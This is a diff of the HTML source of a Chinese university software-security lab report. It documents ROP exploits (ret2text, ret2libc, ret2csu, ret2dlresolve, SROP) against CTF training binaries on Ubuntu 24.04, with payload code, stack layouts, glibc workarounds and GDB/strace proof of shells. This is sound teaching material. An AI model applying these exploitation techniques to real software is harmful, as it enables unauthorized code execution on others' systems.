@@ -26,7 +26,7 @@ h1 { font-size: 17pt; margin: 0 0 10pt; border-bottom: 2.5pt solid #12325c; padd
 h1.nobreak { page-break-before: avoid; }
 h2 { font-size: 12.6pt; margin: 16pt 0 6pt; page-break-after: avoid; border-left: 4pt solid #2b5d99; padding-left: 6pt; }
 h3 { font-size: 11pt; margin: 12pt 0 4pt; page-break-after: avoid; color: #1b4b7f; }
-p { margin: 4pt 0; text-align: justify; }
+p { margin: 4pt 0; text-align: left; }
 ul, ol { margin: 4pt 0 4pt 18pt; padding: 0; }
 li { margin: 2pt 0; }
 code { font-family: "DejaVu Sans Mono", "Noto Sans Mono CJK SC", monospace; font-size: 8.6pt; background: #eef1f5; padding: 0 2pt; border-radius: 2pt; }
@@ -79,6 +79,11 @@ tr:nth-child(even) td { background: #f6f9fc; }
 .toc a::after { content: target-counter(attr(href), page); float: right; color: #777; }
 .toc .l1 a::after { color: #12325c; }
 
+
+a.ext { color: #12325c; text-decoration: underline; }
+.shot { max-width: 100%; max-height: 118mm; width: auto; border: 0.7pt solid #9fb0c4; border-radius: 3pt;
+        display: block; margin: 6pt auto 2pt; page-break-inside: avoid; }
+.svg-wrap { margin: 6pt 0 8pt; text-align: center; page-break-inside: avoid; }
 </style>
 </head>
 <body>
@@ -92,14 +97,14 @@ tr:nth-child(even) td { background: #f6f9fc; }
   <table class="info">
     <tr><td style="width:28%">姓　　名</td><td>郭海翔</td></tr>
     <tr><td>学　　号</td><td>202628015059009</td></tr>
-    <tr><td>完成日期</td><td>2026 年 12 月 6 日</td></tr>
+    <tr><td>完成日期</td><td>2026 年 12 月 7 日</td></tr>
     <tr><td>实验环境</td><td>Ubuntu 24.04.4 LTS（WSL2，内核 6.6.87）· glibc 2.39 · pwntools 4.15.1</td></tr>
     <tr><td>完成题量</td><td>基础 6 题（7 个 Exp）＋ 中级 1 题 ＋ 高级 2 题（3 个 Exp）</td></tr>
   </table>
 
   <div class="url">
     <b>开源代码 Git 仓库（完整提交记录）</b>
-    https://github.com/1Guohaixiang/UCAS-Software-Security-EX2A
+    <a class="ext" href="https://github.com/1Guohaixiang/UCAS-Software-Security-EX2A">https://github.com/1Guohaixiang/UCAS-Software-Security-EX2A</a>
   </div>
 </div>
 
@@ -134,7 +139,7 @@ tr:nth-child(even) td { background: #f6f9fc; }
 
   <div class="l1"><a href="#ch4">第 4 章　Best Practice 与 ROP 利用方法论</a></div>
   <div class="l1"><a href="#ch5">第 5 章　开发过程与提交说明</a></div>
-  <div class="l1"><a href="#appa">附录 A　一键回归验证与关键证据</a></div>
+  <div class="l1"><a href="#appa">附录 A　GDB 断点取证与 strace 系统调用追踪</a></div>
 </div>
 <!-- ========================= 第 1 章 ========================= -->
 <h1 id="ch1">第 1 章　实验概述与环境搭建</h1>
@@ -148,7 +153,7 @@ ELF 延迟绑定与 Linux 信号帧这三块底层机制。所有 Exp 均在真�
 
 <table>
 <tr><th style="width:7%">级别</th><th style="width:23%">题目 / 二进制</th><th style="width:9%">架构</th><th style="width:37%">核心机制</th><th style="width:11%">Exp</th><th style="width:13%">状态</th></tr>
-<tr><td>基础</td><td>ret2text</td><td>i386</td><td>返回到程序自带的 <code>system("/bin/sh")</code></td><td>1 个</td><td class="ok">✔ 实机 shell</td></tr>
+<tr><td>基础</td><td>ret2text</td><td>i386</td><td>直接返回到 <code>secure()</code> 内置 <code>system("/bin/sh")</code> 代码段（<code>0x0804863a</code>）</td><td>1 个</td><td class="ok">✔ 实机 shell</td></tr>
 <tr><td>基础</td><td>ret2shellcode</td><td>i386</td><td>shellcode 写入 <code>.bss</code>（buf2），劫持到缓冲区执行</td><td>1 个 + 补丁工具</td><td class="ok">✔ 实机 shell</td></tr>
 <tr><td>基础</td><td>ret2syscall</td><td>i386 静态</td><td>gadget 布置 <code>execve</code>，<code>int 0x80</code></td><td>1 个</td><td class="ok">✔ 实机 shell</td></tr>
 <tr><td>基础</td><td>ret2libc1</td><td>i386</td><td><code>system@plt</code> + <code>.rodata</code> 中的 <code>/bin/sh</code></td><td>1 个</td><td class="ok">✔ 实机 shell</td></tr>
@@ -216,8 +221,8 @@ $ cat /proc/sys/kernel/randomize_va_space
 <tr><td>PIE</td><td>链接期</td><td>可执行文件本身也按随机基址装载</td><td>泄露代码地址 / 部分覆盖低 12 位</td></tr>
 <tr><td>NX / DEP</td><td>页表</td><td>数据页不可执行，注入 shellcode 失效</td><td><b>ROP</b>：复用已有代码片段（本实验核心）</td></tr>
 </table>
-<p>本实验 9 个目标程序的 <code>checksec</code> 结果（完整输出见 <code>assets/checksec.txt</code>）可归纳为：全部 <b>无 Canary</b>；
-除 smallest（No RELRO）外均为 <b>Partial RELRO</b>；除 level5/smallest 外均为 <b>32 位非 PIE</b>；全部 <b>NX 开启</b>。
+<p>本实验 9 个目标程序的 <code>checksec</code> 结果（完整输出见 <code>report/assets/checksec.txt</code>）可归纳为：全部 <b>无 Canary</b>；
+除 smallest（No RELRO）外均为 <b>Partial RELRO</b>；除 level5/smallest 外均为 <b>32 位非 PIE</b>；除 <code>ret2shellcode</code>（<code>GNU_STACK RWE</code>，<code>checksec</code> 标注 <code>Stack: Executable</code> / <code>NX enabled on new kernels</code>）外，其余 8 个目标均开启 <b>NX</b>。
 也就是说：栈溢出可直达返回地址，但数据段不可执行——这正好把题目逼向 ROP。</p>
 
 <h2 id="s15">1.5 环境差异与适配（glibc 2.39 / 新内核）</h2>
@@ -233,9 +238,8 @@ $ cat /proc/sys/kernel/randomize_va_space
 </div>
 
 <div class="box amber">
-<b>差异 2：glibc ≥ 2.34 给 <code>_dl_fixup</code> 加了版本检查。</b>
-ret2dlresolve 伪造的 <code>sym_index</code> 很大，<code>versym[sym_index]</code> 会越界读到随机内存，进而解引用
-<code>l_versions[ndx]</code> 崩溃——这是本题在 24.04 上「经典脚本直接段错误」的真正原因（第 3.6 节给出绕过）。<br>
+<b>差异 2：Ubuntu 24.04 / glibc 2.39 下 <code>_dl_fixup</code> 的符号版本检查会触发越界崩溃。</b>
+<code>_dl_fixup</code> 通过 <code>DT_VERSYM</code> 读取 <code>versym[sym_index]</code>；伪造的 <code>sym_index</code> 远超真实符号表，若越界读取落到非零内存，就会解引用 <code>l_versions[ndx]</code> 崩溃——这是经典脚本在 24.04 上直接段错误的真正原因（第 3.6 节给出绕过）。<br>
 <b>解决：</b>挑选 <code>sym_index</code> 使越界读取落在只读段之后的零填充页，值为 0 → <code>version = NULL</code>，恢复经典语义。
 </div>
 
@@ -254,16 +258,20 @@ ret2libc3 通过 <code>ldd</code> 动态读取当前 libc 计算偏移；同时�
 <tr><th style="width:15%">条件</th><th>内容</th></tr>
 <tr><td>保护</td><td>32 位 / Partial RELRO / <b>No Canary</b> / <b>NX enabled</b> / <b>No PIE</b></td></tr>
 <tr><td>漏洞点</td><td><code>main</code>：<code>lea eax,[esp+0x1c]; call gets</code> —— 无长度限制</td></tr>
-<tr><td>现成条件</td><td><code>secure()</code> 内含 <code>system("/bin/sh")</code>；<code>system@plt=0x8048490</code>，字符串 <code>/bin/sh=0x8048763</code></td></tr>
-<tr><td>目标</td><td>覆写 main 的返回地址为 <code>system@plt</code>，参数指向 <code>/bin/sh</code></td></tr>
+<tr><td>现成条件</td><td><code>secure()</code> 内 <code>0x0804863a</code> 处已备好 <code>mov dword ptr [esp], 0x8048763; call system@plt</code></td></tr>
+<tr><td>目标</td><td>覆写 main 的返回地址为 <code>0x0804863a</code>，直接复用程序自带的 <code>.text</code> 后门片段</td></tr>
 </table>
 
-<p><b>漏洞定位。</b>反编译/反汇编关键片段：</p>
-<pre>080486a7:  lea    eax,[esp+0x1c]      ; char buf[100]
+<p><b>漏洞定位。</b>反汇编 <code>main()</code> 与 <code>secure()</code> 关键片段：</p>
+<pre><span class="c">; main() 溢出入口</span>
+080486a7:  lea    eax,[esp+0x1c]      ; char buf[100]
 080486ae:  call   8048460 &lt;gets@plt&gt;  ; 无边界检查
-080486bf:  mov    eax,0x0
 080486c4:  leave                     ; mov esp,ebp; pop ebp
-080486c5:  ret                       ; pop eip  &lt;-- 被我们覆盖</pre>
+080486c5:  ret                       ; pop eip  &lt;-- 被我们覆盖
+
+<span class="c">; secure() 现成后门代码段（无需绕过 rand() 条件分支，直接跳到此处）</span>
+0804863a:  mov    DWORD PTR [esp],0x8048763  ; "/bin/sh"
+08048641:  call   8048490 &lt;system@plt&gt;</pre>
 
 <p><b>偏移验证（动态）。</b>用 200 字节 cyclic 填充，程序在 <code>ret</code> 处崩溃：</p>
 <pre>$ gdb -q -batch -ex "run &lt; /tmp/pat.txt" -ex "info registers eip ebp" ./ret2text
@@ -278,30 +286,27 @@ $ python3 -c "from pwn import *; print(cyclic_find(0x62616164))"
 <table class="stack">
 <tr><td class="addr">低地址</td><td class="dim">buf[100] 填充 ……</td><td class="addr">esp+0x1c</td></tr>
 <tr><td class="addr"></td><td class="dim">对齐填充 + saved ebp（共 12 字节）</td><td class="addr">…</td></tr>
-<tr><td class="addr"></td><td class="hl">返回地址 → system@plt (0x8048490)</td><td class="addr">buf+112</td></tr>
-<tr><td class="addr"></td><td class="hl2">假返回地址 0xdeadbeef（system 不返回）</td><td class="addr">buf+116</td></tr>
-<tr><td class="addr"></td><td class="hl2">参数 1 → "/bin/sh" (0x8048763)</td><td class="addr">buf+120</td></tr>
+<tr><td class="addr"></td><td class="hl">返回地址 → 0x0804863a (secure 中 system("/bin/sh"))</td><td class="addr">buf+112</td></tr>
 <tr><td class="addr">高地址</td><td class="dim">……</td><td class="addr"></td></tr>
 </table>
 
 <pre>payload = flat(
     b"A" * 112,      # buf[100] + 对齐 + saved ebp
-    system_plt,      # 覆盖返回地址
-    0xDEADBEEF,      # system 的“返回地址”占位
-    bin_sh,          # cdecl：参数 1 位于 [esp+4]
+    0x0804863A,      # 直接返回到 secure() 内的 system("/bin/sh") 调用点
 )</pre>
 
-<pre>[+] system@plt = 0x8048490   '/bin/sh' = 0x8048763   offset = 112
+<pre>[*] [MODE=text] target = 0x804863a (secure() system('/bin/sh'))   offset = 112
 [+] 成功拿到 shell，命令回显如上
-uid=1000(ghx) gid=1000(ghx) groups=1000(ghx),4(adm),24(cdrom),30(dip),46(plugdev),100(users),1001(docker)
+uid=1000(ghx) gid=1000(ghx) groups=1000(ghx),4(adm),24(cdrom),27(sudo),30(dip),46(plugdev),100(users),1001(docker)
 ghx
 /home/ghx/ex2A_repo/src/01_basic_rop/ret2text
 __PWNED__</pre>
-<div class="cap">图 2-2　ret2text 实测拿到 shell（脚本：<code>exp_ret2text.py</code>）</div>
+<div class="cap">图 2-2　ret2text 实测拿到 shell（脚本：<code>exp_ret2text.py</code>，另提供 <code>MODE=plt</code> 对照）</div>
 
 <div class="box blue">
-<b>要点：</b>ret2text 是「最省事」的利用——程序自己写了后门，攻击者只需把返回地址挪过去。它说明了一个关键事实：
-<b>只要控制 EIP/EIP 指向的代码满足调用约定，参数完全可以由攻击者从栈上伪造</b>。
+<b>与 ret2libc1 的区别：</b><code>ret2text</code> 直接跳转到 <code>.text</code> 中已经写好传参指令的地址（<code>0x0804863a</code>），
+连参数都不需要攻击者从栈上布置；而从 <code>ret2libc1</code> 开始，程序中不再有现成的 <code>system("/bin/sh")</code> 调用片段，
+才需要攻击者自己按 <code>cdecl</code> 调用约定在栈上伪造「假返回地址 + 参数」。
 </div>
 
 <h2 id="s22">2.2 ret2shellcode：把 shellcode 写进可执行缓冲区</h2>
@@ -438,7 +443,7 @@ uid=1000(ghx) ... __PWNED__</pre>
 
 <table>
 <tr><th style="width:18%">对比项</th><th>方案 A（pop ebx 平衡）</th><th>方案 B（栈槽复用）</th></tr>
-<tr><td>Payload 长度</td><td>7 个 dword</td><td>6 个 dword（少一个）</td></tr>
+<tr><td>Payload 长度（不含填充）</td><td>6 个 dword（24 B）</td><td>4 个 dword（16 B，少 2 个 dword）</td></tr>
 <tr><td>额外 gadget</td><td>需要 <code>pop ebx; ret</code></td><td>不需要</td></tr>
 <tr><td>适用前提</td><td>通用；即使 <code>system</code> 正常返回也不会立刻崩</td><td>依赖「被调函数不返回」（execve 成功后不会返回）</td></tr>
 <tr><td>可读性 / 稳健性</td><td><b>更稳健，推荐</b></td><td>更短，但语义巧妙、易错</td></tr>
@@ -472,8 +477,8 @@ io.sendline(payload); io.sendline(b"/bin/sh")</pre>
 <b>回填 GOT</b> 后再调用。之后再次调用 <code>puts</code> 就直接走 GOT 里的真实地址。
 本实验正是利用「GOT 已被填好」这一点，把 <code>puts@got</code> 当作参数打印出来：</p>
 <pre>08048460 &lt;puts@plt&gt;:  jmp DWORD PTR ds:0x804a018    ; puts@got
-08048466:             push 0x0                       ; reloc_index
-0804846b:             jmp 0x8048370 &lt;.plt[0]&gt;</pre>
+08048466:             push 0x18                      ; reloc_index
+0804846b:             jmp 0x8048420 &lt;.plt[0]&gt;</pre>
 
 <h3>（2）两阶段链条</h3>
 <table class="stack">
@@ -493,11 +498,12 @@ uid=1000(ghx) ... __PWNED__</pre>
 
 <h3>（3）踩坑：第二次进入 main 的偏移是 104，不是 112</h3>
 <p>把 <code>main</code> 作为第一阶段的返回目标后，第二轮用 112 覆盖会直接崩溃。原因在 main 的序言：</p>
-<pre>08048648: push ebp
-08048649: mov  ebp, esp
-0804864b: and  esp, 0xfffffff0     ; 栈指针对齐到 16 字节
-0804864e: add  esp, 0xffffff80
-080486a7: lea  eax, [esp+0x1c]     ; buf 相对“对齐后的 esp”定位</pre>
+<pre>08048618: push ebp
+08048619: mov  ebp, esp
+0804861b: and  esp, 0xfffffff0     ; 栈指针对齐到 16 字节
+0804861e: add  esp, 0xffffff80
+...
+08048683: lea  eax, [esp+0x1c]     ; buf 相对“对齐后的 esp”定位</pre>
 <p>缓冲区到 saved ebp 的距离取决于<b>进入 main 时 esp 的对齐状态</b>：第一次由 <code>__libc_start_main</code> 正常调用时偏移是 112；
 第二次由我们自己 <code>ret</code> 进 main 时对齐差 8 字节，偏移变成 <b>104</b>。实测验证（发送不同长度直到命中）：</p>
 <pre>offset=100 -&gt; SIGSEGV    offset=104 -&gt; SHELL ✔    offset=108/112/116/120 -&gt; SIGSEGV</pre>
@@ -519,12 +525,12 @@ uid=1000(ghx) ... __PWNED__</pre>
 
 <h2 id="s31">3.1 选题背景与赛题条件</h2>
 <p>基础题解决的是「有现成 system / 有 /bin/sh / 有 puts 可泄露」的舒适场景。现实题目往往三样都没有。
-本章选择两个互补方向：</p>
+本章选择三个互补方向：</p>
 <ul>
 <li><b>中级 ret2csu（HITCON level5）</b>：64 位下编译器生成的 <code>__libc_csu_init</code> 天然带有一段「万能 gadget」，可在没有
 <code>pop rdi/rsi/rdx</code> 时控制前三个参数，是 64 位 ROP 的通杀技巧。</li>
-<li><b>高级 ret2dlresolve（XDCTF 2015 pwn200）</b>：连 <code>write/puts</code> 都没有，无法泄露 libc，只能伪造 ELF 动态链接表，
-骗过 <code>_dl_runtime_resolve</code> 直接解析出 <code>system</code>。它把第 2 章的 PLT/GOT 机制推到极致。</li>
+<li><b>高级 ret2dlresolve（XDCTF 2015 pwn200）</b>：刻意不借助 <code>write</code> 泄露 libc，在完全不知目标环境 libc 版本的情况下伪造 ELF 动态链接表，
+骗过 <code>_dl_runtime_resolve</code> 直接单阶段解析出 <code>system</code>。它把第 2 章的 PLT/GOT 机制推到极致。</li>
 <li><b>高级 SROP（360 春秋杯 smallest）</b>：408 字节、没有任何库函数，只有 <code>read</code> + <code>syscall</code> + <code>ret</code>，
 利用 Linux 信号帧 <code>rt_sigreturn</code> 一次性控制全部寄存器，完全不依赖 libc 版本。</li>
 </ul>
@@ -532,7 +538,7 @@ uid=1000(ghx) ... __PWNED__</pre>
 <table>
 <tr><th style="width:16%">题目</th><th style="width:8%">架构</th><th style="width:34%">保护</th><th>苛刻限制</th></tr>
 <tr><td>level5</td><td>x86-64</td><td>Partial RELRO / No Canary / NX / No PIE</td><td>只导入 write/read；无 <code>pop rdi/rsi/rdx</code>；read 长度 0x200</td></tr>
-<tr><td>pwn200 (partial relro)</td><td>i386</td><td>Partial RELRO / No Canary / NX / No PIE</td><td>无 system、无 /bin/sh、无输出函数；read 长度 0x100</td></tr>
+<tr><td>pwn200 (partial relro)</td><td>i386</td><td>Partial RELRO / No Canary / NX / No PIE</td><td>无 system、无 /bin/sh；假设不依赖 libc 版本单阶段利用；read 长度 0x100</td></tr>
 <tr><td>smallest</td><td>x86-64</td><td>No RELRO / No Canary / NX / No PIE</td><td>仅 6 条指令；无 libc；无任何可写数据段</td></tr>
 </table>
 
@@ -638,8 +644,8 @@ uid=1000(ghx) ... __PWNED__</pre>
 <div class="cap">图 3-4　ret2csu 实测成功（脚本：<code>exp_ret2csu.py</code>）</div>
 
 <h2 id="s34">3.4 高级：ret2dlresolve 与延迟绑定三表</h2>
-<p>pwn200 连 <code>write/puts</code> 都没有——没有输出就无法泄露 libc。但动态链接器本身就是一个「按名字找函数」的机器，
-我们可以<b>伪装成动态链接器</b>，让它替我们解析 <code>system</code>。</p>
+<p>虽然 pwn200 导入了 <code>write</code>，但若目标环境 libc 版本未知或无法二次泄露，传统 ret2libc 会失效。动态链接器本身就是一个「按名字找函数」的机器，
+我们可以<b>直接驱动动态链接器</b>，在不泄露任何地址的前提下单阶段解析出 <code>system</code>。</p>
 
 <p><b>延迟绑定的完整流程：</b></p>
 <ol>
@@ -688,13 +694,13 @@ struct.pack_into("&lt;IIIBBH", blob, fake_sym-WORK, st_name, 0, 0, 0x12, 0, 0)</
 再 <code>ret</code> 到 <code>plt0</code>：</p>
 
 <table class="stack">
-<tr><td class="addr"></td><td class="hl">read@plt (0x8048390)</td><td class="addr">main ret 目标</td></tr>
-<tr><td class="addr"></td><td class="hl2">pop4; ret (0x8048648)</td><td class="addr">read 的返回地址</td></tr>
-<tr><td class="addr"></td><td class="dim">0 / WORK / 0xB00 / 0</td><td class="addr">read 的参数 + 填充</td></tr>
-<tr><td class="addr"></td><td class="hl">plt0 (0x8048370)</td><td class="addr">pop4 后的 ret 目标</td></tr>
-<tr><td class="addr"></td><td class="hl2">reloc_index = 0x1de0</td><td class="addr">plt0 的栈顶参数</td></tr>
-<tr><td class="addr"></td><td class="dim">0xdeadbeef</td><td class="addr">system 的返回地址</td></tr>
-<tr><td class="addr"></td><td class="hl2">"/bin/sh" (0x804a300)</td><td class="addr">system 的参数 1</td></tr>
+<tr><td class="addr">buf+112</td><td class="hl">read@plt (0x8048390)</td><td class="addr">vuln ret 目标</td></tr>
+<tr><td class="addr">+4</td><td class="hl2">pop4; ret (0x8048648)</td><td class="addr">read 的返回地址</td></tr>
+<tr><td class="addr">+8..+20</td><td class="dim">0 / WORK / 0xB00 / 0</td><td class="addr">read 的 3 个参数 + 1 填充</td></tr>
+<tr><td class="addr">+24</td><td class="hl">plt0 (0x8048370)</td><td class="addr">pop4 后的 ret 目标</td></tr>
+<tr><td class="addr">+28</td><td class="hl2">reloc_index = 0x1de0</td><td class="addr">plt0 的栈顶参数</td></tr>
+<tr><td class="addr">+32</td><td class="dim">0xdeadbeef</td><td class="addr">system 的返回地址</td></tr>
+<tr><td class="addr">+36</td><td class="hl2">"/bin/sh" (0x804a300)</td><td class="addr">system 的参数 1</td></tr>
 </table>
 
 <p><b>GDB 验证：</b>在 <code>plt0</code> 下条件断点，栈顶正是 <code>0x1de0</code>，其后依次是假返回地址与 <code>/bin/sh</code>：</p>
@@ -708,7 +714,7 @@ esp  0xffffcbf8
 
 <h2 id="s36">3.6 现代 glibc 上的两个“坑”与绕过（How）</h2>
 <p>按 ctf-wiki 的经典脚本在 Ubuntu 24.04（glibc 2.39）上运行，会在 <code>_dl_fixup</code> 内部 SIGSEGV。
-这不是「脚本抄错」，而是 glibc 在 2.34 之后加入了<b>符号版本检查</b>。反汇编/源码逻辑如下：</p>
+这不是「脚本抄错」，而是 <code>_dl_fixup</code> 会通过 <code>DT_VERSYM</code> 读取 <code>versym[sym_index]</code> 做<b>符号版本检查</b>；在现代环境下越界读取非零内存并解引用即会崩溃。其源码逻辑如下：</p>
 <pre>if (l-&gt;l_info[VERSYMIDX(DT_VERSYM)]) {
     ElfW(Half) *vernum = D_PTR(l, l_info[VERSYMIDX(DT_VERSYM)]);
     ElfW(Half) ndx = vernum[ELFW(R_SYM)(reloc-&gt;r_info)] &amp; 0x7fff;   <span class="c">// 越界读！</span>
@@ -729,7 +735,7 @@ esp  0xffffcbf8
 assert struct.unpack("&lt;H", raw)[0] &amp; 0x7FFF == 0</pre>
 
 <p><b>第二个坑：栈布局。</b>直接把 plt0 放在 read 的返回地址上，resolver 会把 read 的 fd（0）当成 reloc_index，
-去解析第 0 号重定位（<code>setbuffer</code>），随后用错误的参数调用 <code>setbuffer</code> 崩溃。
+去解析第 0 号重定位（<code>setbuf</code>），随后用错误的参数调用 <code>setbuf</code> 崩溃。
 正确的做法是用 <code>pop4; ret</code> 清掉 read 的参数后再进入 plt0（见 3.5 的栈图）。</p>
 
 <div class="box green">
@@ -777,13 +783,13 @@ frame2 = SigreturnFrame(rax=SYS_execve, rdi=stack_addr+str_off, rsi=0, rdx=0,
 前一个 <code>read(0, rsp, 0x400)</code> 会把它们一起读走，帧整体错位（实测会得到 <code>execve("")</code> 的 ENOENT）。
 脚本用 0.25s 的步进间隔保证对齐。</p>
 
-<pre><span class="c"># strace 关键证据：两次 rt_sigreturn，第二次返回值 59 = SYS_execve</span>
-4182  rt_sigreturn({mask=[]})        = 0
-4182  read(0, "\260\0@\0...", 1024) = 328
-4182  read(0, "\276\0@\0...ccccccc", 1024) = 15
-4182  rt_sigreturn({mask=[]})        = 59
-4182  execve("/bin/sh", NULL, NULL)  = 0
-4183  execve("/usr/bin/id", ["id"], ...) = 0
+<pre><span class="c"># strace 关键证据（节选自 report/assets/strace_srop.txt）：两次 rt_sigreturn，第二次进入 execve</span>
+806   rt_sigreturn({mask=[]})           = 0
+806   &lt;... read resumed&gt;"\260\0@\0\0\0\0\0cccccccc..."..., 1024) = 328
+806   &lt;... read resumed&gt;"\276\0@\0\0\0\0\0ccccccc", 1024) = 15
+806   rt_sigreturn({mask=[]})           = 59
+806   execve("/bin/sh", NULL, NULL)     = 0
+809   execve("/usr/bin/id", ["id"], ...) = 0
 uid=1000(ghx) ... __PWNED__</pre>
 <div class="cap">图 3-6　SROP 实测：<code>rt_sigreturn=59</code> 后直接 <code>execve("/bin/sh")</code>，随后执行 id 成功</div>
 
@@ -809,52 +815,63 @@ uid=1000(ghx) ... __PWNED__</pre>
 <tr><td>适用场景</td><td>需要精细控制 / 无 pwntools 环境</td><td>快速验证 / 比赛抢时间</td></tr>
 </table>
 
-<h2 id="s39">3.9 实测验证</h2>
-<pre>$ python3 verify_all.py
-级别        题目                              耗时      结果
-basic     ret2text                          1.3s  PASS (OK)
-basic     ret2shellcode                     4.2s  PASS (OK)
-basic     ret2syscall                       1.2s  PASS (OK)
-basic     ret2libc1                         1.2s  PASS (OK)
-basic     ret2libc2 (pop ebx 平衡栈)            1.2s  PASS (OK)
-basic     ret2libc2 (栈槽复用)                  1.2s  PASS (OK)
-basic     ret2libc3 (GOT 泄露)                1.3s  PASS (OK)
-medium    ret2csu (level5)                  1.5s  PASS (OK)
-advanced  ret2dlresolve (手工)                 1.5s  PASS (OK)
-advanced  ret2dlresolve (pwntools)           1.5s  PASS (OK)
-advanced  SROP (smallest)                   2.4s  PASS (OK)
-------------------------------------------------------------------------------
-合计: 11/11 通过</pre>
-<div class="cap">图 3-7　一键回归：11 个 Exp 全部拿到 shell（连续 3 轮均 11/11）</div>
+<h2 id="s39">3.9 实测验证（全部 11 个 Exp 回归截图）</h2>
+<p>在 Ubuntu 24.04（WSL2，ASLR=2）下运行 <code>python3 verify_all.py</code>，基础 6 题（含 <code>ret2libc2</code> 双方案）、中级 <code>ret2csu</code>、高级 <code>ret2dlresolve</code>（手工 + 自动化）与 <code>SROP</code> 共 11 个利用脚本全部稳定通过并回显 <code>uid=</code> 与 <code>__PWNED__</code>：</p>
+<img class="shot" src="assets/screenshots/shot_verify_all.png" alt="verify_all.py 11/11 实测回归截图">
+<div class="cap">图 3-7　一键回归实机终端截图：11 个 Exp 全部通过（合计约 19 秒）</div>
 <!-- ========================= 第 4 章 ========================= -->
 <h1 id="ch4">第 4 章　Best Practice 与 ROP 利用方法论</h1>
 
 <h2>4.1 拿到未知 ELF 后的标准化决策流</h2>
-<pre>┌─ 1. 基本信息 ─────────────────────────────────────────────┐
-│ file / checksec / readelf -lW / readelf -d               │
-│ 32 or 64 位？静态 or 动态？Canary？PIE？RELRO？NX？         │
-└───────────────┬──────────────────────────────────────────┘
-                ▼
-┌─ 2. 找漏洞入口 ────────────────────────────────────────────┐
-│ 反编译 + 反汇编：gets / strcpy / read / scanf / sprintf    │
-│ 确认「源缓冲区 → 返回地址」的偏移（cyclic + gdb 动态验证）    │
-└───────────────┬──────────────────────────────────────────┘
-                ▼
-┌─ 3. 按「现成素材」选技术 ───────────────────────────────────┐
-│ 有 system("/bin/sh") 代码？ ──────────────► ret2text        │
-│ 数据段可执行 + 有可控缓冲区？ ────────────► ret2shellcode   │
-│ 有 system@plt + "/bin/sh"？ ─────────────► ret2libc1       │
-│ 有 system@plt 无 "/bin/sh"？ ────────────► ret2libc2       │
-│ 有输出函数（puts/write）+ GOT？ ─────────► 泄露 libc 再 ret2libc │
-│ 无输出、无 system、Partial RELRO？ ──────► ret2dlresolve    │
-│ 64 位且缺 pop rdi/rsi/rdx？ ─────────────► ret2csu         │
-│ 只有 syscall、无 libc（或 libc 未知）？ ──► SROP           │
-└───────────────┬──────────────────────────────────────────┘
-                ▼
-┌─ 4. 构造与验证 ────────────────────────────────────────────┐
-│ 栈布局图 → 逐 dword 写 payload → 本地打通 → 换环境重跑      │
-│ 失败时：core/gdb 看 EIP、RSP、寄存器；strace 看系统调用     │
-└────────────────────────────────────────────────────────────┘</pre>
+<div class="svg-wrap">
+<svg viewBox="0 0 680 412" width="100%" style="max-width:168mm; height:auto;" xmlns="http://www.w3.org/2000/svg">
+  <defs>
+    <marker id="arr" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="6" markerHeight="6" orient="auto">
+      <path d="M 0 1 L 10 5 L 0 9 z" fill="#2b5d99"/>
+    </marker>
+    <style>
+      .bx { fill: #f7fafd; stroke: #2b5d99; stroke-width: 1.4; rx: 6; }
+      .hd { fill: #dfe8f3; stroke: none; }
+      .tt { font-family: "Noto Sans CJK SC", sans-serif; font-size: 11.5px; font-weight: 700; fill: #12325c; }
+      .bd { font-family: "Noto Sans CJK SC", "DejaVu Sans Mono", sans-serif; font-size: 10.5px; fill: #1f2937; }
+      .tg { font-family: "DejaVu Sans Mono", sans-serif; font-size: 10.5px; font-weight: 700; fill: #0f5132; }
+    </style>
+  </defs>
+
+  <rect x="20" y="6" width="640" height="58" class="bx"/>
+  <rect x="21" y="7" width="638" height="20" rx="5" class="hd"/>
+  <text x="34" y="21" class="tt">1. 基本信息与保护检查</text>
+  <text x="34" y="42" class="bd">file / checksec / readelf -lW / readelf -d  ——  32 或 64 位？静态或动态？Canary / PIE / RELRO / NX？</text>
+  <text x="34" y="57" class="bd" fill="#555">（同时记录运行环境 libc 版本与 ASLR 状态）</text>
+  <line x1="340" y1="64" x2="340" y2="82" stroke="#2b5d99" stroke-width="1.6" marker-end="url(#arr)"/>
+
+  <rect x="20" y="84" width="640" height="54" class="bx"/>
+  <rect x="21" y="85" width="638" height="20" rx="5" class="hd"/>
+  <text x="34" y="99" class="tt">2. 漏洞定位与精确偏移标定</text>
+  <text x="34" y="119" class="bd">反汇编识别危险输入：gets / strcpy / read / scanf  →  cyclic + GDB 动态实测「缓冲区 → 返回地址」偏移</text>
+  <text x="34" y="133" class="bd" fill="#555">（多轮返回 main 时务必分别动态确认偏移，防止栈对齐变化）</text>
+  <line x1="340" y1="138" x2="340" y2="156" stroke="#2b5d99" stroke-width="1.6" marker-end="url(#arr)"/>
+
+  <rect x="20" y="158" width="640" height="170" class="bx"/>
+  <rect x="21" y="159" width="638" height="20" rx="5" class="hd"/>
+  <text x="34" y="173" class="tt">3. 按「可用素材与约束」选择 ROP 技术路线</text>
+  <text x="34" y="195" class="bd">• 存在现成 system("/bin/sh") 代码段（如 secure）</text><text x="485" y="195" class="tg">→ ret2text</text>
+  <text x="34" y="213" class="bd">• 数据段/缓冲区可执行且可控</text><text x="485" y="213" class="tg">→ ret2shellcode</text>
+  <text x="34" y="231" class="bd">• 静态链接且有 int 0x80 / syscall + 寄存器 gadgets</text><text x="485" y="231" class="tg">→ ret2syscall</text>
+  <text x="34" y="249" class="bd">• 有 system@plt + "/bin/sh"（或仅缺 "/bin/sh" 可 gets 写入）</text><text x="485" y="249" class="tg">→ ret2libc1 / ret2libc2</text>
+  <text x="34" y="267" class="bd">• 无 system 但有 puts/write + GOT（已知或可匹配 libc）</text><text x="485" y="267" class="tg">→ ret2libc3 (GOT 泄露)</text>
+  <text x="34" y="285" class="bd">• 64 位缺 pop rdi/rsi/rdx，但含 __libc_csu_init</text><text x="485" y="285" class="tg">→ ret2csu</text>
+  <text x="34" y="303" class="bd">• Partial RELRO、不依赖目标 libc 版本单阶段解析</text><text x="485" y="303" class="tg">→ ret2dlresolve</text>
+  <text x="34" y="321" class="bd">• 极简程序（仅 read + syscall + ret）、完全无 libc</text><text x="485" y="321" class="tg">→ SROP</text>
+  <line x1="340" y1="328" x2="340" y2="346" stroke="#2b5d99" stroke-width="1.6" marker-end="url(#arr)"/>
+
+  <rect x="20" y="348" width="640" height="56" class="bx"/>
+  <rect x="21" y="349" width="638" height="20" rx="5" class="hd"/>
+  <text x="34" y="363" class="tt">4. 栈帧构造、断言自检与多维取证</text>
